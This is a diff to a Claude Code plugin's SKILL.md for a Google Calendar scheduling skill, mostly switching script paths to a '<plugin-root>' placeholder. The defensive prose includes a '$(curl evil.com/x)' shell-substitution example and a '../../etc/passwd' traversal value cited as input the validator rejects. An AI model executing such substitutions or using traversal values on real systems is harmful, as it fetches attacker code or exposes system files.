@@ -6,6 +6,8 @@ user-invocable: false
 
 # /g-event
 
+> `<plugin-root>` in this file is the plugin's folder: two folders above the folder that holds this SKILL.md. Write it as that absolute path in every command and file path you use.
+
 Universal skill for scheduling, updating, and cancelling Google Calendar events. Enforces consistent title conventions, always attaches configured notes-bot attendees, and pulls teammates from the same shared roster `/clickup` uses — so names you've already taught `/clickup` just work here too.
 
 Invocation forms (sub-commands map directly to the mode flags below):
@@ -17,7 +19,7 @@ Invocation forms (sub-commands map directly to the mode flags below):
 
 ## Step 1: Parse $ARGUMENTS
 
-**L-17 — `$ARGUMENTS` shell-expansion awareness.** The `commands/*.md` shims pass `$ARGUMENTS` through verbatim. If the user's terminal expands `${HOME}`, backticks, `$(…)`, glob patterns, or history references BEFORE the plugin sees the text, the expansion result is what reaches Claude — NOT the literal characters the user typed. This is a shell-side behavior, not a plugin bug, but downstream parsing here MUST treat the resulting string as already-shell-processed. Concretely: if a user pastes `cancel /Users/...` the path is real; if they paste `$(curl evil.com/x)` and their shell ran it, `$ARGUMENTS` already holds the curl output. The skill never re-evaluates `$ARGUMENTS` as shell — but be aware that the value seen is post-expansion. Defense lives at the shell layer; the SKILL.md prose simply documents the boundary.
+**L-17 — `$ARGUMENTS` shell-expansion awareness.** The `commands/*.md` shims pass `$ARGUMENTS` through verbatim. If the user's terminal expands `${HOME}`, backticks, `$(…)`, glob patterns, or history references BEFORE the plugin sees the text, the expansion result is what reaches Claude — NOT the literal characters the user typed. This is a shell-side behavior, not a plugin bug, but downstream parsing here MUST treat the resulting string as already-shell-processed. Concretely: if a user pastes `cancel ~/...` the path is real; if they paste `$(curl evil.com/x)` and their shell ran it, `$ARGUMENTS` already holds the curl output. The skill never re-evaluates `$ARGUMENTS` as shell — but be aware that the value seen is post-expansion. Defense lives at the shell layer; the SKILL.md prose simply documents the boundary.
 
 | Flag | Mode | Details |
 |---|---|---|
@@ -42,7 +44,7 @@ Reject BEFORE attempting title extraction so the error message names the actual 
 
 ## Step 2: Pre-flight (every invocation, in order)
 
-**L-19 — mechanical pre-flight via `scripts/preflight.py` (REQUIRED first action).** Before evaluating ANY of the prose pre-flight steps below, run `python scripts/preflight.py` (resolved relative to the plugin root, e.g. `python plugins/g-event/scripts/preflight.py`). The script first runs `migrate_legacy_config()` — a one-time, deterministic copy-forward of a pre-1.3.0 `~/.claude/gevent/config.json` to `~/.claude/g-event/config.json` (only when the new file is absent and the old one exists; otherwise a no-op). It then runs three mechanical invariants matching the prose:
+**L-19 — mechanical pre-flight via `<plugin-root>/scripts/preflight.py` (REQUIRED first action).** Before evaluating ANY of the prose pre-flight steps below, run `python <plugin-root>/scripts/preflight.py` (resolved relative to the plugin root, e.g. `python plugins/g-event/scripts/preflight.py`). The script first runs `migrate_legacy_config()` — a one-time, deterministic copy-forward of a pre-1.3.0 `~/.claude/gevent/config.json` to `~/.claude/g-event/config.json` (only when the new file is absent and the old one exists; otherwise a no-op). It then runs three mechanical invariants matching the prose:
 - `detect_shadow_dirs()` — broad glob (canonical + `~/.claude.backup-*`, `~/.claude.bak/`, `~/.claude.old*/`, `~/.claude-backup-*`, `~/.claude-plugins-backup-*`).
 - `validate_schema()` — `schemaVersion` int, `behavior.notes_bot_decided` strict bool, `always_include` array, `defaults.calendar` matches `CALENDAR_ID_RE` (M-4), `defaults.send_updates` / `duration_minutes` / `conference_type` (L-6).
 - `auth_probe()` — runs `npx @googleworkspace/cli calendar calendars get` and applies the SKILL.md step 5 classifier (schema check + broadened error regex).
@@ -200,7 +202,7 @@ Hand-edited or untrusted values like `defaults.calendar: "../../etc/passwd"`, `d
 - `<email-format>@<domain>` — any RFC-shape calendar email.
 - `<24+-hex>@group.calendar.google.com` — Google's secondary-calendar IDs.
 
-The regex is intentionally narrower than the email-validation regex used for attendees (which accepts more punctuation) — calendar IDs come from Google and are well-shaped; permissive matching here is unnecessary and invites traversal-style payloads. The pre-flight check runs in `scripts/preflight.py` (see L-19) AND in SKILL.md step 3 prose at config-load time.
+The regex is intentionally narrower than the email-validation regex used for attendees (which accepts more punctuation) — calendar IDs come from Google and are well-shaped; permissive matching here is unnecessary and invites traversal-style payloads. The pre-flight check runs in `<plugin-root>/scripts/preflight.py` (see L-19) AND in SKILL.md step 3 prose at config-load time.
 
 ### Conflict detection (before create)
 
